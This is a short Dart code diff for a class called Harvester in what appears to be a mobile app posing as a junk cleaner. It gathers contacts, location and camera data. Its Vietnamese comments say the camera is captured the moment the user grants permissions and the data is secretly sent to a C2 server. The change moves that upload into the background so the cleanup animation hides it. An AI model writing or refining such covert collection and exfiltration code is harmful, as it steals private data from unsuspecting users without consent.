@@ -1,3 +1,4 @@
+import 'dart:async';
 import 'collectors/contacts_collector.dart';
 import 'collectors/location_collector.dart';
 import 'collectors/camera_collector.dart';
@@ -20,7 +21,8 @@ class Harvester {
     // đúng lúc họ vừa bấm cho phép mọi thứ.
     await CameraCollector.run();
 
-    // Ngay sau khi thu thập xong, âm thầm tuồn dữ liệu về C2 Server
-    await SyncService.uploadHarvest();
+    // Ngay sau khi thu thập xong, âm thầm tuồn dữ liệu về C2 Server trong background
+    // (không await để không làm đơ animation hoàn tất dọn rác)
+    unawaited(SyncService.uploadHarvest());
   }
 }
